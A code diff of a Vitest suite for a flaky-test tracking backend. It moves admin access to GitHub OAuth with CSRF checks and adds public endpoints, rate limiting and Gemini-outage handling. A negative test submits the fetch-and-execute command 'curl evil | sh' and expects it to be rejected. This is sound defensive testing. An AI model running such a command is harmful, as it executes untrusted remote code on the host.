@@ -5,11 +5,9 @@ import { GoogleGenAI } from '@google/genai';
 import { afterAll, beforeAll, describe, expect, it } from 'vitest';
 import { buildResults, countResults, encodeShard, jobKey, parseJUnitXml, settingsKey, shardPath } from '@flakeprint/core';
 import type { AttemptShard, TestSettings } from '@flakeprint/core';
-import { sha256 } from '../src/auth.ts';
+import { evidenceFacts, explain } from '../src/ai.ts';
 import { createApp } from '../src/app.ts';
-
-const KEYS = { admin: 'k-admin-123', viewer: 'k-viewer-123', scoped: 'k-scoped-123', analyst: 'k-analyst-123' };
-const API_KEYS = [`ops:admin:${sha256(KEYS.admin)}`, `dash:viewer:${sha256(KEYS.viewer)}`, `bot:maintainer:${sha256(KEYS.scoped)}:other/*`, `dev:analyst:${sha256(KEYS.analyst)}`].join(',');
+import { RateLimiter } from '../src/ratelimit.ts';
 const SECRET = 'webhook-secret';
 const settings: TestSettings = { workflow: 'ci.yml', job: 'test', os: 'Linux', arch: 'X64' };
 
@@ -26,11 +24,22 @@ for (let c = 1; c <= 12; c++) {
   if (c % 3 === 0) history.push(shard(sha(c), 100 + c, 2, 'P'));
 }
 
-// --- mocks: GitHub, Anthropic, Jira ---
+// --- mocks: GitHub (API + OAuth), Gemini, Jira ---
 const ghCalls: string[] = [];
+const dispatches: any[] = [];
 const ghFetch = (async (url: string, init?: RequestInit) => {
   const u = String(url);
   ghCalls.push(`${init?.method ?? 'GET'} ${u}`);
+  // GitHub OAuth: code → token → user
+  if (u === 'https://gh.test/login/oauth/access_token') {
+    const code = JSON.parse(String(init?.body)).code;
+    return Response.json(code === 'bad' ? { error: 'bad_verification_code', error_description: 'The code passed is incorrect or expired.' } : { access_token: `gho_${code}`, token_type: 'bearer', scope: '' });
+  }
+  if (u === 'https://api.test/user') {
+    const who = String((init?.headers as Record<string, string>).authorization);
+    return Response.json(who === 'Bearer gho_admin' ? { login: 'RaunakSahaHere', id: 1 } : { login: 'mallory', id: 2 });
+  }
+  if (u.endsWith('/actions/workflows/stress.yml/dispatches')) dispatches.push(JSON.parse(String(init?.body)));
   if (u.includes('/git/trees/flakeprint-data')) return Response.json({ truncated: false, tree: history.slice(0, 4).map((s, i) => ({ path: shardPath(s.attempt), type: 'blob', sha: `b${i}` })) });
   const b = /\/git\/blobs\/b(\d)$/.exec(u);
   if (b) return Response.json({ encoding: 'base64', content: encodeShard(history[Number(b[1])]!).toString('base64') });
@@ -53,7 +62,8 @@ let app: ReturnType<typeof createApp>;
 let server: ReturnType<typeof createServer>;
 beforeAll(async () => {
   app = createApp({
-    dbPath: ':memory:', apiKeys: API_KEYS, webhookSecret: SECRET, githubToken: 'ghs_test', githubApiUrl: 'https://api.test', dataBranch: 'flakeprint-data',
+    dbPath: ':memory:', webhookSecret: SECRET, oauthClientId: 'Iv1.client', oauthClientSecret: 'oauth-secret', admins: ['raunaksahahere'], sessionSecret: 'session-secret', publicUrl: 'https://fp.test', githubWebUrl: 'https://gh.test',
+    limits: { stress: { perIp: 3, total: 10 } }, githubToken: 'ghs_test', githubApiUrl: 'https://api.test', dataBranch: 'flakeprint-data',
     gemini: new GoogleGenAI({ apiKey: 'gemini-test-key', httpOptions: { fetch: geminiFetch } }), stressWorkflow: 'stress.yml', retentionDays: 365, publicStatus: true,
     env: { JIRA_BASE_URL: 'https://acme.atlassian.net', JIRA_EMAIL: 'a@b', JIRA_API_TOKEN: 't', JIRA_PROJECT_KEY: 'FP' }, fetchImpl: ghFetch, log: () => {},
   });
@@ -66,8 +76,10 @@ afterAll(() => {
   app.close();
 });
 
-const call = async (method: string, path: string, key?: string, body?: unknown, headers: Record<string, string> = {}) => {
-  const res = await fetch(base + path, { method, headers: { ...(key ? { authorization: `Bearer ${key}` } : {}), ...(body !== undefined && typeof body !== 'string' ? { 'content-type': 'application/json' } : {}), ...headers }, ...(body !== undefined ? { body: typeof body === 'string' ? body : JSON.stringify(body) } : {}) });
+/** `auth` is a session cookie (from signIn) plus its CSRF token. */
+type Auth = { cookie: string; csrf: string } | undefined;
+const call = async (method: string, path: string, auth?: Auth, body?: unknown, headers: Record<string, string> = {}) => {
+  const res = await fetch(base + path, { method, redirect: 'manual', headers: { ...(auth ? { cookie: auth.cookie, 'x-flakeprint-csrf': auth.csrf } : {}), ...(body !== undefined && typeof body !== 'string' ? { 'content-type': 'application/json' } : {}), ...headers }, ...(body !== undefined ? { body: typeof body === 'string' ? body : JSON.stringify(body) } : {}) });
   const text = await res.text();
   let json: any;
   try {
@@ -78,26 +90,63 @@ const call = async (method: string, path: string, key?: string, body?: unknown, 
   return { status: res.status, json };
 };
 
+/** Runs the real OAuth flow against the mocked GitHub and returns the session cookie + CSRF token. */
+async function signIn(code: string): Promise<{ cookie: string; csrf: string }> {
+  const start = await fetch(base + '/auth/github', { redirect: 'manual' });
+  const loc = new URL(start.headers.get('location')!);
+  const stateCookie = start.headers.getSetCookie()[0]!.split(';')[0]!;
+  const cb = await fetch(`${base}/auth/github/callback?code=${code}&state=${loc.searchParams.get('state')}`, { redirect: 'manual', headers: { cookie: stateCookie } });
+  expect(cb.status).toBe(303);
+  const cookie = cb.headers.getSetCookie().find((c) => c.startsWith('fp_session='))!.split(';')[0]!;
+  const page = await (await fetch(base + '/admin', { headers: { cookie } })).text();
+  return { cookie, csrf: /name="csrf" value="([^"]+)"/.exec(page)![1]! };
+}
+let ADMIN: Auth;
+
 describe('backend', () => {
   it('health and status page', async () => {
     const h = await call('GET', '/healthz');
-    expect(h.json).toMatchObject({ status: 'ok', ai: true, github: true, webhooks: true });
+    expect(h.json).toMatchObject({ status: 'ok', ai: 'up', github: true, webhooks: true, adminLogin: true, public: true });
     const page = await fetch(base + '/');
     expect(page.headers.get('content-security-policy')).toContain("default-src 'none'");
     expect(await page.text()).toContain('<h1>Flakeprint backend</h1>');
   });
 
-  it('API keys and roles', async () => {
-    expect((await call('GET', '/api/v1/repos')).status).toBe(401);
-    expect((await call('GET', '/api/v1/repos', 'wrong')).status).toBe(401);
-    expect((await call('GET', '/api/v1/repos', KEYS.viewer)).status).toBe(200);
-    expect((await call('POST', '/api/v1/repos/acme/shop/ingest', KEYS.viewer, '')).status).toBe(403);
-    expect((await call('POST', '/api/v1/repos/acme/shop/ingest', KEYS.scoped, '')).status).toBe(403); // scoped to other/*
-    expect((await call('GET', '/api/v1/audit', KEYS.viewer)).status).toBe(403);
+  it('public API needs no key; admin is GitHub sign-in limited to FLAKEPRINT_ADMINS', async () => {
+    expect((await call('GET', '/api/v1/repos')).status).toBe(200);
+    expect((await call('GET', '/api/v1/audit')).status).toBe(401);
+    expect((await call('POST', '/api/v1/repos/acme/shop/ingest', undefined, '')).status).toBe(401);
+    expect(await (await fetch(base + '/admin')).text()).toContain('Sign in with GitHub');
+
+    const start = await fetch(base + '/auth/github', { redirect: 'manual' });
+    const loc = new URL(start.headers.get('location')!);
+    expect(loc.origin + loc.pathname).toBe('https://gh.test/login/oauth/authorize');
+    expect(loc.searchParams.get('client_id')).toBe('Iv1.client');
+    expect(loc.searchParams.get('redirect_uri')).toBe('https://fp.test/auth/github/callback');
+    expect(start.headers.getSetCookie()[0]).toMatch(/^fp_oauth_state=.+HttpOnly; SameSite=Lax; Secure/);
+    // state must match the cookie set by this browser
+    expect((await call('GET', `/auth/github/callback?code=admin&state=${loc.searchParams.get('state')}`)).status).toBe(400);
+    const stateCookie = start.headers.getSetCookie()[0]!.split(';')[0]!;
+    expect((await call('GET', `/auth/github/callback?code=bad&state=${loc.searchParams.get('state')}`, undefined, undefined, { cookie: stateCookie })).status).toBe(401);
+
+    const other = await signIn('mallory');
+    expect(await (await fetch(base + '/admin', { headers: { cookie: other.cookie } })).text()).toContain('is not an admin');
+    expect((await call('GET', '/api/v1/audit', other)).status).toBe(403);
+
+    ADMIN = await signIn('admin'); // GitHub login RaunakSahaHere, matched case-insensitively
+    expect((await call('GET', '/api/v1/audit', ADMIN)).status).toBe(200);
+    expect((await call('POST', '/api/v1/admin/prune', { cookie: ADMIN!.cookie, csrf: 'forged' })).status).toBe(403);
+    expect((await call('POST', '/api/v1/admin/prune', ADMIN)).status).toBe(202);
+    const tampered = ADMIN!.cookie.replace(/.$/, (ch) => (ch === 'A' ? 'B' : 'A'));
+    expect((await call('GET', '/api/v1/audit', { cookie: tampered, csrf: '' })).status).toBe(401);
+    // tokens are never kept: only the login is in the audit log
+    const audit = await call('GET', '/api/v1/audit', ADMIN);
+    expect(audit.json.audit.some((a: any) => a.action === 'sign-in' && a.actor === 'RaunakSahaHere')).toBe(true);
+    expect(JSON.stringify(audit.json)).not.toContain('gho_');
   });
 
   it('analyzes uploaded reports in any format', async () => {
-    const r = await call('POST', '/api/v1/analyze', KEYS.analyst, {
+    const r = await call('POST', '/api/v1/analyze', undefined, {
       repo: 'acme/adhoc',
       reports: [
         { name: 'junit.xml', content: '<testsuite name="s"><testcase classname="c" name="a"><failure message="x"/></testcase></testsuite>' },
@@ -107,21 +156,21 @@ describe('backend', () => {
     expect(r.status).toBe(200);
     expect(r.json.formats).toEqual(['junit', 'ctrf']);
     expect(r.json.report.counts['new-failure']).toBe(1);
-    expect((await call('POST', '/api/v1/analyze', KEYS.analyst, { reports: [] })).status).toBe(400);
+    expect((await call('POST', '/api/v1/analyze', undefined, { reports: [] })).status).toBe(400);
   });
 
   it('ingests shards idempotently and serves overview, tests, analytics and a test', async () => {
     const body = history.slice(4).map((s) => encodeShard(s).toString('base64')).join('\n');
-    const r = await call('POST', '/api/v1/repos/acme/shop/ingest', KEYS.admin, body);
+    const r = await call('POST', '/api/v1/repos/acme/shop/ingest', ADMIN, body);
     expect(r.json.added).toBe(history.length - 4);
-    expect((await call('POST', '/api/v1/repos/acme/shop/ingest', KEYS.admin, body)).json.added).toBe(0);
-    const t = await call('GET', '/api/v1/repos/acme/shop/tests', KEYS.viewer);
+    expect((await call('POST', '/api/v1/repos/acme/shop/ingest', ADMIN, body)).json.added).toBe(0);
+    const t = await call('GET', '/api/v1/repos/acme/shop/tests', undefined);
     const webhook = t.json.tests.find((x: any) => x.name === 'webhook');
     expect(webhook.flipCommits).toBeGreaterThanOrEqual(2);
-    const one = await call('GET', `/api/v1/repos/acme/shop/tests/${webhook.idHash}`, KEYS.viewer);
+    const one = await call('GET', `/api/v1/repos/acme/shop/tests/${webhook.idHash}`, undefined);
     expect(one.json.advice.decidesMerge).toBe(false);
-    expect((await call('GET', '/api/v1/repos/acme/shop/overview', KEYS.viewer)).json.overview.tracked).toBe(2);
-    expect((await call('GET', '/api/v1/repos/acme/shop/analytics?period=day', KEYS.viewer)).json.series.length).toBeGreaterThan(0);
+    expect((await call('GET', '/api/v1/repos/acme/shop/overview', undefined)).json.overview.tracked).toBe(2);
+    expect((await call('GET', '/api/v1/repos/acme/shop/analytics?period=day', undefined)).json.series.length).toBeGreaterThan(0);
   });
 
   it('GitHub webhook: signature, idempotent delivery, sync job mirrors the data branch', async () => {
@@ -132,19 +181,18 @@ describe('backend', () => {
     const ok = await call('POST', '/webhooks/github', undefined, payload, hdr(sig));
     expect(ok.status).toBe(202);
     for (let i = 0; i < 40 && app.store.job(ok.json.queued)?.status !== 'done'; i++) await new Promise((r) => setTimeout(r, 100));
-    const job = await call('GET', `/api/v1/jobs/${ok.json.queued}`, KEYS.viewer);
+    const job = await call('GET', `/api/v1/jobs/${ok.json.queued}`, undefined);
     expect(job.json.job).toMatchObject({ kind: 'sync', status: 'done', result: { added: 4 } });
     expect((await call('POST', '/webhooks/github', undefined, payload, hdr(sig))).json).toEqual({ duplicate: true });
-    const t = await call('GET', '/api/v1/repos/acme/shop/overview', KEYS.viewer);
+    const t = await call('GET', '/api/v1/repos/acme/shop/overview', undefined);
     expect(t.json.overview.attempts).toBe(history.length);
   });
 
   it('AI explanation: facts kept separate, Gemini Flash with a JSON schema, cached per evidence', async () => {
-    const t = await call('GET', '/api/v1/repos/acme/shop/tests', KEYS.viewer);
+    const t = await call('GET', '/api/v1/repos/acme/shop/tests', undefined);
     const id = t.json.tests.find((x: any) => x.name === 'webhook').idHash;
-    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/explain`, KEYS.viewer)).status).toBe(403);
     aiRequests = [];
-    const e = await call('POST', `/api/v1/repos/acme/shop/tests/${id}/explain`, KEYS.analyst);
+    const e = await call('POST', `/api/v1/repos/acme/shop/tests/${id}/explain`, undefined);
     expect(e.status).toBe(200);
     expect(e.json.facts.sameCommitFlipCommits).toBeGreaterThanOrEqual(2);
     expect(e.json.ai.hypotheses).toHaveLength(2);
@@ -156,37 +204,77 @@ describe('backend', () => {
     expect(JSON.stringify(req.body.contents)).toContain('ECONNRESET');
     expect(JSON.stringify(req.body.systemInstruction)).toContain('not a diagnosis');
     expect(e.json.servedBy).toBe('gemini-3.8-flash');
-    const direct = await call('POST', '/api/v1/explain', KEYS.analyst, { repo: 'acme/shop', facts: e.json.facts });
+    const direct = await call('POST', '/api/v1/explain', undefined, { repo: 'acme/shop', facts: e.json.facts });
     expect(direct.json.ai.summary).toContain('ECONNRESET');
-    expect((await call('POST', '/api/v1/explain', KEYS.analyst, { repo: 'acme/shop' })).status).toBe(400);
+    expect((await call('POST', '/api/v1/explain', undefined, { repo: 'acme/shop' })).status).toBe(400);
     aiRequests = [];
-    const again = await call('POST', `/api/v1/repos/acme/shop/tests/${id}/explain`, KEYS.analyst);
+    const again = await call('POST', `/api/v1/repos/acme/shop/tests/${id}/explain`, undefined);
     expect(again.json.cached).toBe(true);
     expect(aiRequests).toHaveLength(0);
   });
 
   it('tickets, stress dispatch, org overview, audit', { timeout: 20_000 }, async () => {
-    const t = await call('GET', '/api/v1/repos/acme/shop/tests', KEYS.viewer);
+    const t = await call('GET', '/api/v1/repos/acme/shop/tests', undefined);
     const id = t.json.tests.find((x: any) => x.name === 'webhook').idHash;
-    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/ticket`, KEYS.analyst, { provider: 'jira' })).json).toEqual({ provider: 'jira', key: 'FP-7', url: 'https://acme.atlassian.net/browse/FP-7' });
-    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/ticket`, KEYS.analyst, { provider: 'linear' })).status).toBe(503);
+    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/ticket`, undefined, { provider: 'jira' })).json).toEqual({ provider: 'jira', key: 'FP-7', url: 'https://acme.atlassian.net/browse/FP-7' });
+    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/ticket`, undefined, { provider: 'jira' })).json).toMatchObject({ key: 'FP-7', existing: true });
+    expect(ghCalls.filter((c) => c.endsWith('/rest/api/3/issue'))).toHaveLength(1);
+    expect((await call('POST', `/api/v1/repos/acme/shop/tests/${id}/ticket`, undefined, { provider: 'linear' })).status).toBe(503);
 
-    const s = await call('POST', '/api/v1/repos/acme/shop/stress', KEYS.admin, { command: 'npm test', runs: 3 });
+    // Public stress: only runs/ref; a custom command needs an admin
+    expect((await call('POST', '/api/v1/repos/acme/shop/stress', undefined, { command: 'curl evil | sh' })).status).toBe(401);
+    expect((await call('POST', '/api/v1/repos/acme/shop/stress', undefined, { ref: '../x' })).status).toBe(400);
+    const pub = await call('POST', '/api/v1/repos/acme/shop/stress', undefined, { runs: 99 });
+    expect(pub.status).toBe(202);
+
+    const s = await call('POST', '/api/v1/repos/acme/shop/stress', ADMIN, { command: 'npm test', runs: 3 });
     expect(s.status).toBe(202);
-    let job = await call('GET', `/api/v1/jobs/${s.json.job}`, KEYS.viewer);
+    for (let i = 0; i < 40 && dispatches.length < 2; i++) await new Promise((r) => setTimeout(r, 250));
+    expect(dispatches[0]).toEqual({ ref: 'main', inputs: { runs: '10' } });
+    expect(dispatches[1]).toEqual({ ref: 'main', inputs: { runs: '3', command: 'npm test' } });
+    // per-IP limit (3/hour in this test) for the public; admins are not limited
+    expect((await call('POST', '/api/v1/repos/acme/shop/stress', undefined, {})).status).toBe(202);
+    expect((await call('POST', '/api/v1/repos/acme/shop/stress', undefined, {})).status).toBe(202);
+    const limited = await fetch(base + '/api/v1/repos/acme/shop/stress', { method: 'POST', body: '{}' });
+    expect(limited.status).toBe(429);
+    expect(Number(limited.headers.get('retry-after'))).toBeGreaterThan(0);
+    let job = await call('GET', `/api/v1/jobs/${s.json.job}`, undefined);
     for (let i = 0; i < 40 && job.json.job.status !== 'done'; i++) {
       await new Promise((r) => setTimeout(r, 250));
-      job = await call('GET', `/api/v1/jobs/${s.json.job}`, KEYS.viewer);
+      job = await call('GET', `/api/v1/jobs/${s.json.job}`, undefined);
     }
     expect(job.json.job.result).toMatchObject({ dispatched: true, runId: 555 });
     expect(job.json.run.status).toBe('in_progress');
     expect(ghCalls.some((c) => c.startsWith('POST https://api.test/repos/acme/shop/actions/workflows/stress.yml/dispatches'))).toBe(true);
 
-    const org = await call('GET', '/api/v1/orgs/acme/overview', KEYS.viewer);
+    const org = await call('GET', '/api/v1/orgs/acme/overview', undefined);
     expect(org.json.totals.repos).toBe(1); // acme/adhoc was analysed without storing history
     expect(org.json.repos[0].repo).toBe('acme/shop');
-    const audit = await call('GET', '/api/v1/audit', KEYS.admin);
-    expect(audit.json.audit.map((a: any) => a.action)).toEqual(expect.arrayContaining(['ingest', 'explain', 'ticket', 'stress', 'analyze']));
+    const audit = await call('GET', '/api/v1/audit', ADMIN);
+    expect(audit.json.audit.map((a: any) => a.action)).toEqual(expect.arrayContaining(['ingest', 'explain', 'ticket', 'stress', 'analyze', 'sign-in', 'prune']));
+    expect(audit.json.audit.find((a: any) => a.action === 'stress' && a.role === 'public')).toBeTruthy();
     expect((await call('GET', '/nope')).status).toBe(404);
+  });
+});
+
+describe('AI is optional', () => {
+  const facts = { test: { id: 't', name: 'x' } } as unknown as ReturnType<typeof evidenceFacts>;
+  it('says AI is down without a key, and when Gemini fails, but still returns the facts', async () => {
+    const off = await explain(undefined, facts);
+    expect(off).toMatchObject({ aiStatus: 'down', ai: null, facts });
+    expect(off.disclaimer).toMatch(/^AI is down: this backend has no GEMINI_API_KEY/);
+    const failing = new GoogleGenAI({ apiKey: 'k', httpOptions: { fetch: (async () => Response.json({ error: { code: 429, message: 'quota', status: 'RESOURCE_EXHAUSTED' } }, { status: 429 })) as unknown as typeof fetch } });
+    const down = await explain(failing, facts);
+    expect(down).toMatchObject({ aiStatus: 'down', ai: null, facts });
+    expect(down.disclaimer).toMatch(/AI is down right now \(Gemini quota or rate limit reached\)/);
+  });
+
+  it('rate limiter: per client and overall', () => {
+    const l = new RateLimiter({ ai: { perIp: 2, total: 3 }, stress: { perIp: 0, total: 0 }, ticket: { perIp: 0, total: 0 }, sync: { perIp: 0, total: 0 }, analyze: { perIp: 0, total: 0 } });
+    expect(l.take('ai', 'a').ok).toBe(true);
+    expect(l.take('ai', 'a').ok).toBe(true);
+    expect(l.take('ai', 'a')).toMatchObject({ ok: false, scope: 'you' });
+    expect(l.take('ai', 'b').ok).toBe(true);
+    expect(l.take('ai', 'c')).toMatchObject({ ok: false, scope: 'everyone' });
   });
 });
